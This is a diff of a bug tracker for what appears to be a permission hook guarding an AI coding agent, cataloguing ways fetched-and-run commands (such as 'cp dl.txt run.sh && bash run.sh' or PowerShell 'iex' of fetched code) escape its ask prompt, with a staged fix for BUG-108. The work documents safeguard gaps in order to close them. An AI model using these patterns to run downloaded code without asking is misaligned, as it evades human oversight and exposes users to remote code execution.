@@ -119,7 +119,7 @@ Statuses: `OPEN` (confirmed, not fixed) → `SMOKE-TESTING` (fix applied, verify
 | BUG-105 | IN-PROGRESS | HIGH (install route): `pwsh x.ps1` after a download is silent; pwsh's first bare argument is the `-File` script |
 | BUG-106 | IN-PROGRESS | HIGH (install route): a shell option that takes a value hides the script (`bash -o pipefail x.sh`, `bash -O extglob x.sh`) |
 | BUG-107 | IN-PROGRESS | MEDIUM (install route): interpreter option values and preloads hide a fetched file (`python -W ignore x.py`, `python -m x`, `node -r ./x.js -e 1`, `node --import ./x.mjs -e 1`) |
-| BUG-108 | OPEN | HIGH (install route): a file an earlier call fetched, copied or moved and run in the same later command is silent (`cp dl.txt run.sh && bash run.sh`) |
+| BUG-108 | IN-PROGRESS | HIGH (install route): a file an earlier call fetched, copied or moved and run in the same later command is silent (`cp dl.txt run.sh && bash run.sh`) |
 | BUG-109 | OPEN | MEDIUM (install route): fetched content run through `/dev/stdin`, `xargs ... bash -c`, or `bash -c "$(cat x.sh)"` after the fetch is silent |
 | BUG-110 | OPEN | MEDIUM (install route): PowerShell fetched code kept in a variable (`$s = irm URL; iex $s`) or made into a script block (`[scriptblock]::Create((irm URL))`) runs silently |
 | BUG-111 | OPEN | MEDIUM (install route): a Write, Edit or command can change an installed plugin's files or Claude Code's plugin records under `<config>/plugins/` with no ask |
@@ -2983,13 +2983,13 @@ Cause: `runsFetched()` takes `operands[0]`, which is the value of `-W`; `-m` nam
 
 ### BUG-108: A file fetched earlier, copied and run in the same later command is silent
 
-**Status:** OPEN · **Found:** 2026-12-02
+**Status:** IN-PROGRESS · **Found:** 2026-12-02
 
 Re-probe at `5b3fa8f`, P1 (BUG-096). An earlier call ran `curl -fsSL https://example.test/i.sh -o dl.txt`; the current call `cp dl.txt run.sh && bash run.sh` is silent in both modes. So are `mv dl.txt run.sh && bash run.sh`, `cat dl.txt > run.sh && sh run.sh` and `mkdir -p t && cp dl.txt t/a.sh && sh t/a.sh`. The copy made in a separate earlier call asks.
 
 Cause: the BUG-096 block keeps only run files that are on disk, so a file this command writes before running it is dropped before `carryMarks()` can mark it.
 
-Not started.
+**Fix (staged, not applied).** A run file counts when it is on disk or in `bashTargets` (this command writes it). With the transcript unreadable, such a file is judged by the files on disk it is made from (a source only removed by the command, as `mv` removes, still counts): it asks unless git has them committed as they are. Tests "BUG-108: ...": the report's four commands (bypass), the first in default mode (ask, reason naming both steps), `cp` and `mv` with the transcript unreadable, and silent `printf ... > run.sh && bash run.sh` and a copy of a file no call fetched; 6 of 8 red at `55cc027` (before the `mv` fallback test was added), 9 of 9 green.
 
 ### BUG-109: Fetched content run through /dev/stdin, xargs or a substitution of the fetched file is silent
 
